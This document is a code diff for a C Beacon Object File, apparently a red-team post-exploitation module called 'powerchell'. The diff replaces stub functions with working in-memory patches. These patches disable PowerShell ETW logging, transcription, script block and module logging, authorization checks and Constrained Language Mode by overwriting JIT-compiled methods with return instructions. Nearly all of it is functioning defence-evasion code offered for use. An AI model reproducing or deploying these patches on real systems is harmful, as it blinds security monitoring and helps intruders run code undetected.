@@ -214,33 +214,347 @@ static BOOL AppendStr(char** pBuf, SIZE_T* pCap, SIZE_T* pLen, const char* s)
 }
 
 // ---------------------------
-// Bypass / patch stubs (ported as placeholders; no AMSI in BOF)
+// Bypass / in-proc patching helpers
+// ---------------------------
+
+static BOOL PatchBytes(void* pAddr, const unsigned char* patch, SIZE_T patchLen)
+{
+    DWORD oldProt = 0;
+    if (!pAddr || !patch || patchLen == 0)
+        return FALSE;
+
+    if (!KERNEL32$VirtualProtect(pAddr, patchLen, PAGE_EXECUTE_READWRITE, &oldProt))
+        return FALSE;
+
+    MSVCRT$memcpy(pAddr, patch, patchLen);
+    KERNEL32$FlushInstructionCache(KERNEL32$GetCurrentProcess(), pAddr, patchLen);
+
+    (void)KERNEL32$VirtualProtect(pAddr, patchLen, oldProt, &oldProt);
+    return TRUE;
+}
+
+static BOOL GetTypeFromMscorlib(AppDomain* ad, LPCWSTR typeName, Type** ppType)
+{
+    Assembly* a = NULL;
+    if (!AppDomainLoadAssemblyByName(ad, L"mscorlib", &a))
+        return FALSE;
+
+    BOOL ok = AssemblyGetType(a, typeName, ppType);
+    a->lpVtbl->Release((IAssembly*)a);
+    return ok;
+}
+
+static BOOL GetTypeFromAssembly(AppDomain* ad, LPCWSTR asmName, LPCWSTR typeName, Type** ppType)
+{
+    Assembly* a = NULL;
+    if (!AppDomainLoadAssemblyByName(ad, asmName, &a))
+        return FALSE;
+
+    BOOL ok = AssemblyGetType(a, typeName, ppType);
+    a->lpVtbl->Release((IAssembly*)a);
+    return ok;
+}
+
+static BOOL GetMethodInfoByNameAndArgCount(AppDomain* ad, Type* tClass, LPCWSTR methodName, LONG nbArgs, VARIANT* pOutMethodInfo)
+{
+    // Enumerate methods via System.Type.GetMethods(BindingFlags)
+    // Return a MethodInfo object (VARIANT) matching name + parameter count.
+    Type* tSystemType = NULL;
+    Type* tMethodInfoType = NULL;
+    BOOL ok = FALSE;
+
+    VARIANT vtClassType;
+    VariantInitEmpty(&vtClassType);
+    vtClassType.vt = VT_UNKNOWN;
+    vtClassType.punkVal = (IUnknown*)tClass;
+
+    VARIANT vtMethods;
+    VariantInitEmpty(&vtMethods);
+
+    if (!GetTypeFromMscorlib(ad, L"System.Type", &tSystemType))
+        goto cleanup;
+
+    if (!GetTypeFromMscorlib(ad, L"System.Reflection.MethodInfo", &tMethodInfoType))
+        goto cleanup;
+
+    // flags: include everything so we can find internal methods
+    LONG flags = (LONG)(BindingFlags_Instance | BindingFlags_Static | BindingFlags_Public | BindingFlags_NonPublic | BindingFlags_DeclaredOnly);
+
+    VARIANT vFlags;
+    VariantFromI4(&vFlags, flags);
+    SAFEARRAY* args = MakeVariantArgs(&vFlags, 1);
+    if (!args)
+        goto cleanup;
+
+    if (!InvokeMember(tSystemType, L"GetMethods", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtClassType, args, &vtMethods))
+    {
+        OLEAUT32$SafeArrayDestroy(args);
+        goto cleanup;
+    }
+
+    OLEAUT32$SafeArrayDestroy(args);
+
+    if (!(vtMethods.vt & VT_ARRAY) || !vtMethods.parray)
+        goto cleanup;
+
+    LONG lb = 0, ub = -1;
+    if (OLEAUT32$SafeArrayGetLBound(vtMethods.parray, 1, &lb) != S_OK)
+        goto cleanup;
+    if (OLEAUT32$SafeArrayGetUBound(vtMethods.parray, 1, &ub) != S_OK)
+        goto cleanup;
+
+    VARIANT* pElems = NULL;
+    if (OLEAUT32$SafeArrayAccessData(vtMethods.parray, (void**)&pElems) != S_OK)
+        goto cleanup;
+
+    for (LONG i = lb; i <= ub; i++)
+    {
+        VARIANT vtMi;
+        VariantInitEmpty(&vtMi);
+        vtMi = pElems[i - lb];
+
+        // Name
+        VARIANT vtName;
+        VariantInitEmpty(&vtName);
+        if (!InvokeMember(tMethodInfoType, L"Name", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_GetProperty), vtMi, NULL, &vtName))
+            continue;
+
+        BOOL nameMatch = (vtName.vt == VT_BSTR && KERNEL32$lstrcmpW(vtName.bstrVal, methodName) == 0);
+        OLEAUT32$VariantClear(&vtName);
+        if (!nameMatch)
+            continue;
+
+        // Parameter count
+        VARIANT vtParams;
+        VariantInitEmpty(&vtParams);
+        if (!InvokeMember(tMethodInfoType, L"GetParameters", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtMi, NULL, &vtParams))
+            continue;
+
+        LONG plb = 0, pub = -1;
+        LONG pcount = 0;
+        if ((vtParams.vt & VT_ARRAY) && vtParams.parray)
+        {
+            if (OLEAUT32$SafeArrayGetLBound(vtParams.parray, 1, &plb) == S_OK && OLEAUT32$SafeArrayGetUBound(vtParams.parray, 1, &pub) == S_OK)
+                pcount = (pub - plb + 1);
+        }
+        OLEAUT32$VariantClear(&vtParams);
+
+        if (pcount == nbArgs)
+        {
+            // return MethodInfo
+            MSVCRT$memset(pOutMethodInfo, 0, sizeof(*pOutMethodInfo));
+            *pOutMethodInfo = vtMi;
+            ok = TRUE;
+            break;
+        }
+    }
+
+    OLEAUT32$SafeArrayUnaccessData(vtMethods.parray);
+
+cleanup:
+    if (tMethodInfoType) tMethodInfoType->lpVtbl->Release((IType*)tMethodInfoType);
+    if (tSystemType) tSystemType->lpVtbl->Release((IType*)tSystemType);
+    OLEAUT32$VariantClear(&vtMethods);
+
+    return ok;
+}
+
+static BOOL GetJitAddressFromMethodInfo(AppDomain* ad, VARIANT vtMethodInfo, ULONG_PTR* pAddr)
+{
+    // MethodInfo.MethodHandle -> RuntimeHelpers.PrepareMethod -> RuntimeMethodHandle.GetFunctionPointer
+    Type* tMethodInfoType = NULL;
+    Type* tRuntimeHelpers = NULL;
+    Type* tRuntimeMethodHandle = NULL;
+    BOOL ok = FALSE;
+
+    VARIANT vtHandle;
+    VariantInitEmpty(&vtHandle);
+
+    VARIANT vtEmpty;
+    VariantInitEmpty(&vtEmpty);
+
+    VARIANT vtFnPtr;
+    VariantInitEmpty(&vtFnPtr);
+
+    if (!GetTypeFromMscorlib(ad, L"System.Reflection.MethodInfo", &tMethodInfoType))
+        goto cleanup;
+    if (!GetTypeFromMscorlib(ad, L"System.Runtime.CompilerServices.RuntimeHelpers", &tRuntimeHelpers))
+        goto cleanup;
+    if (!GetTypeFromMscorlib(ad, L"System.RuntimeMethodHandle", &tRuntimeMethodHandle))
+        goto cleanup;
+
+    if (!InvokeMember(tMethodInfoType, L"MethodHandle", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_GetProperty), vtMethodInfo, NULL, &vtHandle))
+        goto cleanup;
+
+    // RuntimeHelpers.PrepareMethod(handle)
+    {
+        SAFEARRAY* args = MakeVariantArgs(&vtHandle, 1);
+        if (!args)
+            goto cleanup;
+
+        VARIANT vtTmp;
+        VariantInitEmpty(&vtTmp);
+        (void)InvokeMember(tRuntimeHelpers, L"PrepareMethod", (BindingFlags)(BindingFlags_Public | BindingFlags_Static | BindingFlags_InvokeMethod), vtEmpty, args, &vtTmp);
+        OLEAUT32$SafeArrayDestroy(args);
+        OLEAUT32$VariantClear(&vtTmp);
+    }
+
+    // handle.GetFunctionPointer()
+    if (!InvokeMember(tRuntimeMethodHandle, L"GetFunctionPointer", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtHandle, NULL, &vtFnPtr))
+        goto cleanup;
+
+    if (vtFnPtr.vt == VT_I8 || vtFnPtr.vt == VT_UI8)
+    {
+        *pAddr = (ULONG_PTR)vtFnPtr.ullVal;
+        ok = TRUE;
+    }
+    else if (vtFnPtr.vt == VT_I4 || vtFnPtr.vt == VT_UI4)
+    {
+        *pAddr = (ULONG_PTR)vtFnPtr.ulVal;
+        ok = TRUE;
+    }
+
+cleanup:
+    if (tRuntimeMethodHandle) tRuntimeMethodHandle->lpVtbl->Release((IType*)tRuntimeMethodHandle);
+    if (tRuntimeHelpers) tRuntimeHelpers->lpVtbl->Release((IType*)tRuntimeHelpers);
+    if (tMethodInfoType) tMethodInfoType->lpVtbl->Release((IType*)tMethodInfoType);
+
+    OLEAUT32$VariantClear(&vtFnPtr);
+    OLEAUT32$VariantClear(&vtHandle);
+    return ok;
+}
+
+static BOOL PatchManagedMethodByName(AppDomain* ad, LPCWSTR asmName, LPCWSTR className, LPCWSTR methodName, LONG nbArgs, const unsigned char* patch, SIZE_T patchLen)
+{
+    Type* tClass = NULL;
+    VARIANT vtMi;
+    VariantInitEmpty(&vtMi);
+
+    if (!GetTypeFromAssembly(ad, asmName, className, &tClass))
+        return FALSE;
+
+    BOOL ok = FALSE;
+    if (GetMethodInfoByNameAndArgCount(ad, tClass, methodName, nbArgs, &vtMi))
+    {
+        ULONG_PTR addr = 0;
+        if (GetJitAddressFromMethodInfo(ad, vtMi, &addr) && addr)
+            ok = PatchBytes((void*)addr, patch, patchLen);
+        OLEAUT32$VariantClear(&vtMi);
+    }
+
+    tClass->lpVtbl->Release((IType*)tClass);
+    return ok;
+}
+
+// ---------------------------
+// Bypasses
 // ---------------------------
 
 static BOOL DisablePowerShellEtwProvider(AppDomain* pAppDomain)
 {
-    // TODO: port full PSEtwLogProvider.m_enabled patch.
-    // Requires additional reflection over fields (GetField/SetValue) or InvokeMember on FieldInfo.
-    (void)pAppDomain;
-    return TRUE; // stub: do not fail script execution
+    // Ported from scrt/PowerChell: set EventProvider.m_enabled = 0
+    Type* tPSEtw = NULL;
+    Type* tEventProvider = NULL;
+    BOOL ok = FALSE;
+
+    VARIANT vtEmpty;
+    VariantInitEmpty(&vtEmpty);
+
+    VARIANT vtProvider;
+    VariantInitEmpty(&vtProvider);
+
+    if (!GetTypeFromAssembly(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.Tracing.PSEtwLogProvider", &tPSEtw))
+        goto cleanup;
+
+    if (!InvokeMember(tPSEtw, L"etwProvider", (BindingFlags)(BindingFlags_NonPublic | BindingFlags_Static | BindingFlags_GetField), vtEmpty, NULL, &vtProvider))
+        goto cleanup;
+
+    if (!GetTypeFromAssembly(pAppDomain, L"System.Core", L"System.Diagnostics.Eventing.EventProvider", &tEventProvider))
+        goto cleanup;
+
+    VARIANT vZero;
+    VariantFromI4(&vZero, 0);
+    SAFEARRAY* args = MakeVariantArgs(&vZero, 1);
+    if (!args)
+        goto cleanup;
+
+    VARIANT vtTmp;
+    VariantInitEmpty(&vtTmp);
+
+    ok = InvokeMember(tEventProvider, L"m_enabled", (BindingFlags)(BindingFlags_NonPublic | BindingFlags_Instance | BindingFlags_SetField), vtProvider, args, &vtTmp);
+
+    OLEAUT32$SafeArrayDestroy(args);
+    OLEAUT32$VariantClear(&vtTmp);
+
+cleanup:
+    if (tEventProvider) tEventProvider->lpVtbl->Release((IType*)tEventProvider);
+    if (tPSEtw) tPSEtw->lpVtbl->Release((IType*)tPSEtw);
+    OLEAUT32$VariantClear(&vtProvider);
+    return ok;
 }
 
 static BOOL PatchTranscriptionOptionFlushContentToDisk(AppDomain* pAppDomain)
 {
-    (void)pAppDomain;
-    return TRUE;
+    const unsigned char p[] = { 0xC3 }; // ret
+    return PatchManagedMethodByName(
+        pAppDomain,
+        L"System.Management.Automation",
+        L"System.Management.Automation.Host.TranscriptionOption",
+        L"FlushContentToDisk",
+        0,
+        p,
+        ARRAYSIZE(p));
 }
 
 static BOOL PatchAuthorizationManagerShouldRunInternal(AppDomain* pAppDomain)
 {
-    (void)pAppDomain;
-    return TRUE;
+    const unsigned char p[] = { 0xC3 }; // ret
+    return PatchManagedMethodByName(
+        pAppDomain,
+        L"System.Management.Automation",
+        L"System.Management.Automation.AuthorizationManager",
+        L"ShouldRunInternal",
+        3,
+        p,
+        ARRAYSIZE(p));
 }
 
 static BOOL PatchSystemPolicyGetSystemLockdownPolicy(AppDomain* pAppDomain)
 {
-    (void)pAppDomain;
-    return TRUE;
+    const unsigned char p[] = { 0x48, 0x31, 0xC0, 0xC3 }; // xor rax,rax; ret
+    return PatchManagedMethodByName(
+        pAppDomain,
+        L"System.Management.Automation",
+        L"System.Management.Automation.Security.SystemPolicy",
+        L"GetSystemLockdownPolicy",
+        0,
+        p,
+        ARRAYSIZE(p));
+}
+
+static BOOL PatchScriptBlockLogging(AppDomain* pAppDomain)
+{
+    const unsigned char p[] = { 0xC3 }; // ret
+    BOOL okAny = FALSE;
+
+    // Best-effort across PS versions
+    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ScriptBlock", L"LogScriptBlock", 2, p, ARRAYSIZE(p));
+    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ScriptBlock", L"LogScriptBlock", 3, p, ARRAYSIZE(p));
+    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ScriptBlock", L"LogScriptBlockCreation", 2, p, ARRAYSIZE(p));
+    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ScriptBlock", L"LogScriptBlockInvocation", 1, p, ARRAYSIZE(p));
+
+    return okAny;
+}
+
+static BOOL PatchModuleLogging(AppDomain* pAppDomain)
+{
+    const unsigned char p[] = { 0xC3 }; // ret
+    BOOL okAny = FALSE;
+
+    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ModuleIntrinsics", L"LogModule", 1, p, ARRAYSIZE(p));
+    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ModuleIntrinsics", L"LogModule", 2, p, ARRAYSIZE(p));
+
+    return okAny;
 }
 
 static void PatchAllTheThings(AppDomain* pAppDomain)
@@ -256,6 +570,12 @@ static void PatchAllTheThings(AppDomain* pAppDomain)
 
     if (!PatchSystemPolicyGetSystemLockdownPolicy(pAppDomain))
         BeaconPrintf(CALLBACK_ERROR, "[powerchell] Failed to disable CLM");
+
+    if (!PatchScriptBlockLogging(pAppDomain))
+        BeaconPrintf(CALLBACK_ERROR, "[powerchell] Failed to disable Script Block Logging (best-effort)");
+
+    if (!PatchModuleLogging(pAppDomain))
+        BeaconPrintf(CALLBACK_ERROR, "[powerchell] Failed to disable Module Logging (best-effort)");
 }
 
 // ---------------------------
